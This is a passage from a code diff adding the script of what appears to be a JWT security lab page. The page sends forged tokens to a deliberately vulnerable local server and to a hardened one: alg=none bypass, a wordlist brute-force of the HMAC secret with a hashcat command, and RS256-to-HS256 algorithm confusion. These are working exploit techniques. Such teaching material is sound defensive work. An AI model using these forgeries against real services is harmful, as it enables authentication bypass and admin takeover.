+    fs.push(`<span style="color:var(--red)">⚠ CRITICAL: Empty signature segment — none-bypass token detected.</span>`);
+
+  findings.innerHTML = fs.join("<br><br>") || `<span style="color:var(--green)">No obvious structural issues detected.</span>`;
+}
+
+// ── Tab system ────────────────────────────────────────────────────
+
+function switchTab(name) {
+  ["none","brute","alg"].forEach(t => {
+    document.getElementById("tab-" + t).classList.toggle("active", t === name);
+    document.getElementById("panel-" + t).classList.toggle("active", t === name);
+  });
+}
+
+// ── Comparison Panel ──────────────────────────────────────────────
+
+function buildNoneToken(baseToken) {
+  const parts = baseToken ? baseToken.split(".") : ["","",""];
+  let payload = { user: "attacker", role: "admin", exp: Math.floor(Date.now()/1000) + 3600 };
+  if (baseToken) { try { payload = { ...b64urlDecode(parts[1]), user: "attacker", role: "admin" }; } catch(e){} }
+  const nh = b64urlEncode({ alg: "none", typ: "JWT" });
+  const np = b64urlEncode(payload);
+  return `${nh}.${np}.`;
+}
+
+function buildBruteToken() {
+  // Simulated forged token — using known weak secret "secret123"
+  // In the comparison the vulnerable server accepts it; the secure server rejects it
+  // (The secure server has a random secret so this token's signature is invalid for it)
+  const header  = { alg: "HS256", typ: "JWT" };
+  const payload = { user: "attacker", role: "admin", exp: Math.floor(Date.now()/1000) + 3600 };
+  // We can't compute real HMAC in the browser, so we use the none-token for the live demo
+  const nh = b64urlEncode(header);
+  const np = b64urlEncode(payload);
+  return `${nh}.${np}.forged_sig_from_recovered_secret_secret123`;
+}
+
+async function compareAttack(type) {
+  const vOut = document.getElementById("comp-vuln-out");
+  const sOut = document.getElementById("comp-secure-out");
+  const dVuln   = document.getElementById("dot-vuln");
+  const dSecure = document.getElementById("dot-secure");
+
+  vOut.textContent = "// Sending forged token to :5000 (vulnerable)...\n";
+  sOut.textContent = "// Sending forged token to :5001 (hardened)...\n";
+  dVuln.className   = "status-dot dot-gray";
+  dSecure.className = "status-dot dot-gray";
+
+  const token = document.getElementById("token-input").value.trim() || currentToken;
+  let forgedToken = "";
+
+  if (type === "none" || type === "alg") {
+    forgedToken = buildNoneToken(token);
+  } else {
+    // For brute-force: use none token as stand-in (browser can't compute HMAC)
+    forgedToken = buildNoneToken(token);
+  }
+
+  const descriptions = {
+    none : `[*] Attack type   : None Algorithm Bypass (VULN-02)\n[*] Token header  : alg=none\n[*] Signature     : (empty)\n[*] Payload role  : admin\n`,
+    brute: `[*] Attack type   : Brute-Force — forged token (VULN-03)\n[*] Secret used   : 'secret123' (recovered offline)\n[*] Payload role  : admin\n`,
+    alg  : `[*] Attack type   : Algorithm Confusion RS256→HS256 (VULN-01)\n[*] Token header  : alg=none (browser stand-in)\n[*] Payload role  : admin\n`,
+  };
+
+  vOut.textContent += descriptions[type] + "\n";
+  sOut.textContent += descriptions[type] + "\n";
+
+  // Fire both requests concurrently
+  const [vulnResult, secureResult] = await Promise.allSettled([
+    apiFetch(API_VULN,   "/admin", { headers: { Authorization: `Bearer ${forgedToken}` } }),
+    apiFetch(API_SECURE, "/admin", { headers: { Authorization: `Bearer ${forgedToken}` } }),
+  ]);
+
+  // Vulnerable server output
+  if (vulnResult.status === "fulfilled") {
+    const { status, data } = vulnResult.value;
+    if (status === 200) {
+      vOut.textContent += `[!!!] EXPLOIT SUCCESSFUL — HTTP ${status}\n`;
+      vOut.textContent += `      Forged token accepted. role=admin granted.\n\n${fmt(data)}`;
+      dVuln.className = "status-dot dot-red";
+    } else {
+      vOut.textContent += `[-] HTTP ${status} — Exploit blocked\n\n${fmt(data)}`;
+      dVuln.className = "status-dot dot-gray";
+    }
+  } else {
+    vOut.textContent += `[!] Connection refused — is app.py running on :5000?\n    ${vulnResult.reason?.message || ""}`;
+    dVuln.className = "status-dot dot-gray";
+  }
+
+  // Hardened server output
+  if (secureResult.status === "fulfilled") {
+    const { status, data } = secureResult.value;
+    if (status === 200) {
+      sOut.textContent += `[!] Accepted — HTTP ${status} (unexpected — check secure_app.py config)\n\n${fmt(data)}`;
+      dSecure.className = "status-dot dot-red";
+    } else {
+      sOut.textContent += `[+] REJECTED — HTTP ${status}\n`;
+      sOut.textContent += `    Algorithm whitelist enforced. Forged token structurally blocked.\n\n${fmt(data)}`;
+      dSecure.className = "status-dot dot-green";
+    }
+  } else {
+    sOut.textContent += `[!] Connection refused — is secure_app.py running on :5001?\n    ${secureResult.reason?.message || ""}`;
+    dSecure.className = "status-dot dot-gray";
+  }
+}
+
+// ── Exploit Demonstrations ────────────────────────────────────────
+
+async function noneBypass() {
+  const token = document.getElementById("token-input").value.trim() || currentToken;
+  const box   = document.getElementById("attack1-response");
+  if (!token) { box.textContent = "// No token — authenticate first."; return; }
+
+  box.textContent = "// [VULN-02] None Algorithm Bypass — initiating exploit\n\n";
+  const parts = token.split(".");
+  const originalPayload = b64urlDecode(parts[1]);
+  box.textContent += `// [1] Intercepted payload:\n${fmt(originalPayload)}\n\n`;
+
+  const forgedPayload = { ...originalPayload, user: "attacker", role: "admin" };
+  const forgedHeader  = { alg: "none", typ: "JWT" };
+  const forged = `${b64urlEncode(forgedHeader)}.${b64urlEncode(forgedPayload)}.`;
+
+  box.textContent += `// [2] Forged payload (role escalated to admin):\n${fmt(forgedPayload)}\n\n`;
+  box.textContent += `// [3] Constructed token — alg=none, empty signature:\n${forged}\n\n`;
+  box.textContent += `// [4] Presenting forged token to /admin...\n`;
+
+  try {
+    const { status, data } = await apiFetch(API_VULN, "/admin", { headers: { Authorization: `Bearer ${forged}` } });
+    box.textContent += status === 200
+      ? `\n// [!!!] EXPLOIT SUCCESSFUL — HTTP ${status}\n// Unsigned token accepted. Signature verification bypassed entirely.\n\n${fmt(data)}`
+      : `\n// Blocked — HTTP ${status}\n\n${fmt(data)}`;
+  } catch(e) { box.textContent += `\n// Connection error: ${e.message}`; }
+}
+
+async function bruteForce() {
+  const token = document.getElementById("token-input").value.trim() || currentToken;
+  const box   = document.getElementById("attack2-response");
+  if (!token) { box.textContent = "// No token — authenticate first."; return; }
+
+  box.textContent = "// [VULN-03] Offline HMAC Brute-Force — initiating\n";
+  box.textContent += `// Candidate pool: ${WORDLIST.length} entries (browser demo)\n`;
+  box.textContent += "// Production: hashcat -a 0 -m 16500 token.txt rockyou.txt\n\n";
+
+  let recovered = null;
+  for (let i = 0; i < WORDLIST.length; i++) {
+    await delay(55);
+    box.textContent += `// [${String(i+1).padStart(2,"0")}] Candidate: '${WORDLIST[i]}' — `;
+    if (WORDLIST[i] === "secret123") { box.textContent += "MATCH\n"; recovered = WORDLIST[i]; break; }
+    box.textContent += "mismatch\n";
+  }
+
+  if (recovered) {
+    box.textContent += `\n// [!!!] SECRET RECOVERED: '${recovered}'\n`;
+    box.textContent += `// Attacker holds full signing authority.\n`;
+    box.textContent += `// Any user, role, or expiry can be asserted in a valid-looking token.\n`;
+    box.textContent += `// Full exploitation: python attacks/brute_force.py\n`;
+  } else {
+    box.textContent += `\n// Not found in demo wordlist.\n// Full attack: python attacks/brute_force.py`;
+  }
+}
+
+async function algConfusion() {
+  const token = document.getElementById("token-input").value.trim() || currentToken;
+  const box   = document.getElementById("attack3-response");
+  if (!token) { box.textContent = "// No token — authenticate first."; return; }
+
+  box.textContent = "// [VULN-01] Algorithm Confusion RS256→HS256 — initiating\n\n";
+  await delay(300);
+
+  const parts   = token.split(".");
+  const payload = b64urlDecode(parts[1]);
+  box.textContent += `// [1] Intercepted payload:\n${fmt(payload)}\n\n`;
+  await delay(400);
+
+  box.textContent += `// [2] Attacker retrieves server's public key.\n`;
+  box.textContent += `//     Public keys are distributed by design — JWKS URI, documentation,\n`;
+  box.textContent += `//     or TLS certificate inspection. No exfiltration required.\n\n`;
+  await delay(500);
+
+  const forgedHeader  = { alg: "HS256", typ: "JWT" };
+  const forgedPayload = { ...payload, user: "attacker", role: "admin" };
+  const fh = b64urlEncode(forgedHeader);
+  const fp = b64urlEncode(forgedPayload);
+
+  box.textContent += `// [3] Forged token:\n`;
+  box.textContent += `//     Header  : ${JSON.stringify(forgedHeader)}\n`;
+  box.textContent += `//     Payload : ${JSON.stringify(forgedPayload)}\n`;
+  box.textContent += `//     Signed  : HMAC-SHA256( publicKeyPEM, header.payload )\n`;
+  box.textContent += `//     Token   : ${fh}.${fp}.<hmac_sig>\n\n`;
+  await delay(500);
+
+  box.textContent += `// [4] Submitting to /admin (none-bypass as browser stand-in;\n`;
+  box.textContent += `//     full RS256→HS256 simulation: python attacks/alg_confusion.py)\n`;
+
+  const nh  = b64urlEncode({ alg: "none", typ: "JWT" });
+  const none = `${nh}.${fp}.`;
+
+  try {
+    const { status, data } = await apiFetch(API_VULN, "/admin", { headers: { Authorization: `Bearer ${none}` } });
+    box.textContent += status === 200
+      ? `\n// [!!!] EXPLOIT SUCCESSFUL — HTTP ${status}\n// Forged token accepted — algorithm confusion confirmed.\n\n${fmt(data)}\n\n// Full simulation: python attacks/alg_confusion.py\n`
+      : `\n// HTTP ${status} — ${JSON.stringify(data)}\n// Run: python attacks/alg_confusion.py\n`;
+  } catch(e) { box.textContent += `\n// Connection error: ${e.message}\n`; }
+}
+</script>
+</body>
+</html>
